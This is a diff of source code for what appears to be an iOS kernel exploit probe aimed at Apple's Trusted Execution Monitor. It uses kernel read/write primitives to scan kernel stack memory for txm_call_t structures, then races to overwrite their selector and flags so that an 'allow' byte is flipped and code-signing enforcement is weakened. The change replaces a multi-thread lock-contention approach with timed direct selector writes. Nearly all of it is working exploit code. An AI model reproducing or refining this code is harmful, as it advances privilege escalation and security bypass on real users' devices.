@@ -530,55 +530,25 @@ static void P1rPostExecAll(uint64_t mapAddr) {
 }
 
 
-extern uint64_t KRWGetSocketPageAlias(void);
-
-static volatile int gP1yContendStop = 0;
-
-typedef kern_return_t (*P1yRemapFn)(mach_port_t, uint64_t*, uint64_t, uint64_t, uint32_t, mach_port_t, uint64_t, uint32_t, vm_prot_t*, vm_prot_t*, uint32_t);
-typedef kern_return_t (*P1yProtFn)(mach_port_t, uint64_t, uint64_t, uint32_t, vm_prot_t);
-typedef kern_return_t (*P1yDeallocFn)(mach_port_t, uint64_t, uint64_t);
-
-static void* P1yContender(void* arg) {
-    uint64_t task = (uint64_t)mach_task_self();
-    P1yRemapFn fnR = (P1yRemapFn)dlsym(RTLD_DEFAULT, "mach_vm_remap");
-    P1yProtFn fnP = (P1yProtFn)dlsym(RTLD_DEFAULT, "mach_vm_protect");
-    P1yDeallocFn fnD = (P1yDeallocFn)dlsym(RTLD_DEFAULT, "mach_vm_deallocate");
-    if (!fnR || !fnP || !fnD || gMainFd < 0) return NULL;
-    void* srcMap = mmap(NULL, 0x40000, PROT_READ | PROT_EXEC, MAP_PRIVATE, gMainFd, 0);
-    if (srcMap == MAP_FAILED) return NULL;
-    uint64_t rot = (uint64_t)(uintptr_t)arg * 0x12345ULL;
-    while (!gP1yContendStop) {
-        uint64_t dst = 0; vm_prot_t cp = 0, mp = 0;
-        uint64_t src = (uint64_t)srcMap + (((rot * 7ULL) & 15ULL) * 0x4000ULL);
-        kern_return_t kr = fnR(mach_task_self(), &dst, 0x4000, 0, 1, mach_task_self(), src, (uint32_t)(rot & 1), &cp, &mp, 2);
-        if (kr == KERN_SUCCESS) {
-            fnP(mach_task_self(), dst, 0x4000, 0, (rot & 2) ? 5 : 7);
-            fnD(mach_task_self(), dst, 0x4000);
-        }
-        rot++;
-    }
-    munmap(srcMap, 0x40000);
-    return NULL;
-}
-
 typedef struct {
     uint32_t o, pOff, csOff, cnt, sel, na, nout;
-} P1yKey;
+    uint64_t origQ0;
+} P1zKey;
 
-static void P1yAddKey(P1yKey* ks, int* nk, uint32_t o, uint32_t pOff, uint32_t csOff, uint32_t sel, uint32_t na, uint32_t nout) {
+static void P1zAddKey(P1zKey* ks, int* nk, uint32_t o, uint32_t pOff, uint32_t csOff, uint32_t sel, uint32_t na, uint32_t nout, uint64_t origQ0) {
     for (int i = 0; i < *nk; i++) {
-        if (ks[i].o == o && ks[i].pOff == pOff) { ks[i].cnt++; return; }
+        if (ks[i].pOff == pOff) { ks[i].cnt++; ks[i].o = o; return; }
     }
-    if (*nk < 300) {
-        P1yKey* k = &ks[*nk];
-        k->o = o; k->pOff = pOff; k->csOff = csOff; k->cnt = 1; k->sel = sel; k->na = na; k->nout = nout;
+    if (*nk < 200) {
+        P1zKey* k = &ks[*nk];
+        k->o = o; k->pOff = pOff; k->csOff = csOff; k->cnt = 1; k->sel = sel; k->na = na; k->nout = nout; k->origQ0 = origQ0;
         (*nk)++;
     }
 }
 
-static void P1ySortKeys(P1yKey* ks, int n) {
+static void P1zSortKeys(P1zKey* ks, int n) {
     for (int i = 1; i < n; i++) {
-        P1yKey t = ks[i]; int j = i - 1;
+        P1zKey t = ks[i]; int j = i - 1;
         while (j >= 0 && ks[j].cnt < t.cnt) { ks[j + 1] = ks[j]; j--; }
         ks[j + 1] = t;
     }
@@ -590,9 +560,9 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       signal(SIGPIPE, SIG_IGN);
       P1rInstallTrap();
       NSString* docsDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1y.log"];
+      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1z.log"];
       gTraceFd = open([tracePath UTF8String], O_WRONLY | O_CREAT | O_TRUNC, 0644);
-      TXMP1_LOG(@"TXMP1 PROBE START v1y (pPtr stack swap to fake sel41 txm_call_t under TXM lock contention)");
+      TXMP1_LOG(@"TXMP1 PROBE START v1z (direct txm_call.selector write on caller-owned P with origQ0 self-timed gate)");
       int st = -1;
       for (int attempt = 0; attempt < 8; attempt++) {
           st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
@@ -629,33 +599,13 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       uint64_t procRO = RCDemoPointerForAccess(TXMP1Read64(selfProc + 0x18));
       uint32_t csflags0 = 0; TXMP1Read(procRO + 0x24, &csflags0, 4);
       uint8_t allow0 = 0; TXMP1Read(txmAS + 0x30, &allow0, 1);
-      uint64_t pageAlias = KRWGetSocketPageAlias();
-      uint64_t fakeP = pageAlias + 0x2000ULL;
-      TXMP1_LOG(@"txmAS=%#llx allow0=%u pageAlias=%#llx fakeP=%#llx", (unsigned long long)txmAS, allow0, (unsigned long long)pageAlias, (unsigned long long)fakeP);
+      TXMP1_LOG(@"txmAS=%#llx allow0=%u csflags=%#x", (unsigned long long)txmAS, allow0, csflags0);
 
-      if (!pageAlias || pageAlias < gKmapMin || pageAlias >= gKmapMax) {
-          int dsl = krw_deinit();
-          TXMP1_LOG(@"TXMP1 DONE krw_deinit=%d bad_pageAlias", dsl);
-          finish(NO);
-          return;
-      }
-      // Build fake txm_call_t at fakeP (ordinary EL1 RW kernel alias of our own page)
-      for (uint32_t off = 0; off < 0x80; off += 8) krw_kwrite64_exact_noreadback(fakeP + off, 0);
-      krw_kwrite64_exact_noreadback(fakeP + 8, 0x0000000100000000ULL); // na=1 at +0xc, bytes 8..11 = 0
-      krw_kwrite64_exact_noreadback(fakeP + 0, 0x29ULL);               // selector=41 at +0, failure_code_silent=0
-      uint32_t chkSel = 0, chkNa = 0, chkNout = 0;
-      TXMP1Read(fakeP, &chkSel, 4); TXMP1Read(fakeP + 0xc, &chkNa, 4); TXMP1Read(fakeP + 0x10, &chkNout, 4);
-      TXMP1_LOG(@"fakeP verify sel=%u na=%u nout=%u", chkSel, chkNa, chkNout);
-
+      // ONLY 1 worker thread, mode 3, no extra contenders (avoid vm_map fragmentation & USB drops)
       gEStage = 0; gEStop = 0; gEPort = 0; gECycles = 0; gP1mMode = 3;
       for (int i = 0; i < P1M_NMODES; i++) { gP1mOps[i] = 0; gP1mOK[i] = 0; gP1mErr[i] = 0; }
       pthread_t wth;
       pthread_create(&wth, NULL, P1mWorker, NULL);
-
-      // 5 extra contention threads hammering global TXM mutex from 5 cores
-      gP1yContendStop = 0;
-      pthread_t cth[5];
-      for (int i = 0; i < 5; i++) pthread_create(&cth[i], NULL, P1yContender, (void*)(uintptr_t)(i + 1));
 
       for (int i = 0; i < 4000 && gEStage != 1; i++) usleep(1000);
       for (int i = 0; i < 2000 && gEPort == 0; i++) usleep(1000);
@@ -673,27 +623,24 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       }
       TXMP1_LOG(@"ksBase=%#llx", (unsigned long long)ksBase);
 
-      uint32_t slotO[8]; uint64_t slotOrigP[8]; int nSlots = 0;
+      uint64_t tgtP[6]; uint64_t tgtOrigQ0[6]; uint64_t tgtQHi[6]; int nTgt = 0;
       uint8_t allowAfter = allow0;
-      uint64_t checks = 0, swaps = 0;
 
       if (ksBase) {
           uint8_t* buf = (uint8_t*)calloc(1, 0x4000);
-          P1yKey keys[300]; int nk = 0; memset(keys, 0, sizeof(keys));
-          uint64_t catA = 0, snapsOK = 0;
+          P1zKey keys[200]; int nk = 0; memset(keys, 0, sizeof(keys));
           struct timespec s0, sn; clock_gettime(CLOCK_MONOTONIC, &s0);
+          int hwin = 0;
           while (1) {
               clock_gettime(CLOCK_MONOTONIC, &sn);
               double el = (double)(sn.tv_sec - s0.tv_sec) + (double)(sn.tv_nsec - s0.tv_nsec) / 1e9;
-              if (el >= 2.5) break;
+              if (el >= 5.0) break;
               if (krw_kreadbuf(ksBase, buf, 0x4000) != KRWStatusOK) continue;
-              snapsOK++;
               uint64_t* q = (uint64_t*)buf;
               for (uint32_t o = 0x100; o <= 0x3e00; o += 8) {
-                  // stp x0(pPtr), x8(csPtr) at [sp,#0x38]: [o]=pPtr, [o+8]=csPtr
-                  uint64_t pp = q[o >> 3];
                   uint64_t cp = q[(o + 8) >> 3];
                   if (cp != ksBase + o + 0xd8ULL) continue;
+                  uint64_t pp = q[o >> 3];
                   if (pp < ksBase + 0x100 || pp >= ksBase + 0x3f00 || (pp & 7)) continue;
                   uint32_t pOff = (uint32_t)(pp - ksBase);
                   uint32_t csOff = (uint32_t)(cp - ksBase);
@@ -701,67 +648,70 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
                   uint32_t sel = P1mRd32(buf + pOff);
                   uint32_t na = P1mRd32(buf + pOff + 0xc);
                   uint32_t nout = P1mRd32(buf + pOff + 0x10);
-                  if (sel < 1 || sel > 56 || sel == 2 || sel == 41 || na < 1 || na > 7 || nout > 6) continue;
+                  if (sel < 1 || sel > 56 || sel == 2 || sel == 41 || na < 1 || na > 5 || nout != 0) continue;
                   if (q[csOff >> 3] != txmAS) continue;
-                  catA++;
-                  P1yAddKey(keys, &nk, o, pOff, csOff, sel, na, nout);
+                  P1zAddKey(keys, &nk, o, pOff, csOff, sel, na, nout, q[pOff >> 3]);
               }
           }
-          P1ySortKeys(keys, nk);
-          TXMP1_LOG(@"HIST1Y snapsOK=%llu catA=%llu uniqueKeys=%d", (unsigned long long)snapsOK, (unsigned long long)catA, nk);
-          for (int i = 0; i < nk && i < 16; i++) {
-              TXMP1_LOG(@"HKEY %d o=%#x pOff=%#x csOff=%#x cnt=%u sel=%u na=%u nout=%u", i, keys[i].o, keys[i].pOff, keys[i].csOff, keys[i].cnt, keys[i].sel, keys[i].na, keys[i].nout);
+          P1zSortKeys(keys, nk);
+          TXMP1_LOG(@"HIST1Z keys=%d ops=%llu ok=%llu err=%u", nk, (unsigned long long)gP1mOps[3], (unsigned long long)gP1mOK[3], gP1mErr[3]);
+          for (int i = 0; i < nk && i < 12; i++) {
+              TXMP1_LOG(@"ZKEY %d pOff=%#x o=%#x csOff=%#x cnt=%u sel=%u na=%u origQ0=%#llx", i, keys[i].pOff, keys[i].o, keys[i].csOff, keys[i].cnt, keys[i].sel, keys[i].na, (unsigned long long)keys[i].origQ0);
           }
-          // Deduplicate by o (same txm_kernel_call stack slot), keep top up to 8 distinct o
-          for (int i = 0; i < nk && nSlots < 8; i++) {
-              BOOL dup = NO;
-              for (int j = 0; j < nSlots; j++) if (slotO[j] == keys[i].o) dup = YES;
-              if (dup) continue;
-              slotO[nSlots] = keys[i].o;
-              slotOrigP[nSlots] = ksBase + keys[i].pOff;
-              nSlots++;
+          // Take top keys with distinct pOff (caller-owned P = ksBase + pOff)
+          for (int i = 0; i < nk && nTgt < 6; i++) {
+              uint32_t na = keys[i].na;
+              tgtP[nTgt] = ksBase + keys[i].pOff;
+              tgtOrigQ0[nTgt] = keys[i].origQ0;
+              tgtQHi[nTgt] = ((uint64_t)na << 32) | 0x00010100ULL; // failure_fatal=0, failure_silent=1, skip_logs=1
+              nTgt++;
           }
           free(buf);
       }
 
       BOOL hit = NO;
-      struct timespec r0, rn, rl; clock_gettime(CLOCK_MONOTONIC, &r0); rl = r0;
-      if (nSlots > 0) {
+      uint64_t checks = 0, writes = 0;
+      struct timespec r0, rn, rl, la; clock_gettime(CLOCK_MONOTONIC, &r0); rl = r0; la = r0;
+      if (nTgt > 0) {
           while (!hit) {
-              for (int k = 0; k < nSlots; k++) {
+              for (int k = 0; k < nTgt; k++) {
                   uint64_t v = 0;
-                  if (krw_kreadbuf(ksBase + slotO[k], &v, 8) != KRWStatusOK) continue;
+                  if (krw_kreadbuf(tgtP[k], &v, 8) != KRWStatusOK) continue;
                   checks++;
-                  if (v == slotOrigP[k]) {
-                      krw_kwrite64_exact_noreadback(ksBase + slotO[k], fakeP);
-                      swaps++;
+                  if (v == tgtOrigQ0[k]) {
+                      krw_kwrite64_exact_noreadback(tgtP[k] + 8, tgtQHi[k]);
+                      krw_kwrite64_exact_noreadback(tgtP[k], 0x29ULL);
+                      writes++;
                   }
               }
+              // Check allowByte roughly every 5ms
               clock_gettime(CLOCK_MONOTONIC, &rn);
+              double dl = (double)(rn.tv_sec - la.tv_sec) + (double)(rn.tv_nsec - la.tv_nsec) / 1e9;
+              if (dl >= 0.005) {
+                  la = rn;
+                  if (TXMP1Read(txmAS + 0x30, &allowAfter, 1) && (allowAfter & 1)) { hit = YES; break; }
+              }
               double sinceLog = (double)(rn.tv_sec - rl.tv_sec) + (double)(rn.tv_nsec - rl.tv_nsec) / 1e9;
               if (sinceLog >= 2.0) {
                   rl = rn;
-                  TXMP1Read(txmAS + 0x30, &allowAfter, 1);
-                  uint64_t fret = 0, f20 = 0;
-                  TXMP1Read(fakeP + 0x14, &fret, 8);
-                  TXMP1Read(fakeP + 0x20, &f20, 8);
+                  uint64_t fret = 0; TXMP1Read(tgtP[0] + 0x14, &fret, 8);
                   double el = (double)(rn.tv_sec - r0.tv_sec) + (double)(rn.tv_nsec - r0.tv_nsec) / 1e9;
-                  TXMP1_LOG(@"RACE1Y t=%.1f checks=%llu swaps=%llu fret=%#llx f20=%#llx allow=%u", el, (unsigned long long)checks, (unsigned long long)swaps, (unsigned long long)fret, (unsigned long long)f20, allowAfter);
-                  if (allowAfter & 1) { hit = YES; break; }
+                  TXMP1_LOG(@"RACE1Z t=%.1f checks=%llu writes=%llu ops=%llu ok=%llu err=%u lastRet0=%#llx allow=%u",
+                            el, (unsigned long long)checks, (unsigned long long)writes,
+                            (unsigned long long)gP1mOps[3], (unsigned long long)gP1mOK[3], gP1mErr[3],
+                            (unsigned long long)fret, allowAfter);
               }
               double elTot = (double)(rn.tv_sec - r0.tv_sec) + (double)(rn.tv_nsec - r0.tv_nsec) / 1e9;
-              if (elTot >= 60.0) break;
+              if (elTot >= 55.0) break;
           }
       }
 
       TXMP1Read(txmAS + 0x30, &allowAfter, 1);
-      gEStop = 1; gP1yContendStop = 1; __sync_synchronize();
+      gEStop = 1; __sync_synchronize();
       pthread_join(wth, NULL);
-      for (int i = 0; i < 5; i++) pthread_join(cth[i], NULL);
-
       TXMP1Read(txmAS + 0x30, &allowAfter, 1);
       uint32_t csflagsEnd = 0; TXMP1Read(procRO + 0x24, &csflagsEnd, 4);
-      TXMP1_LOG(@"FINAL allowByte=%u csflags=%#x checks=%llu swaps=%llu", allowAfter, csflagsEnd, (unsigned long long)checks, (unsigned long long)swaps);
+      TXMP1_LOG(@"FINAL allowByte=%u csflags=%#x checks=%llu writes=%llu ops=%llu", allowAfter, csflagsEnd, (unsigned long long)checks, (unsigned long long)writes, (unsigned long long)gP1mOps[3]);
 
       if (allowAfter & 1) {
           uint64_t f8q = TXMP1Read64(map + 0xf8);
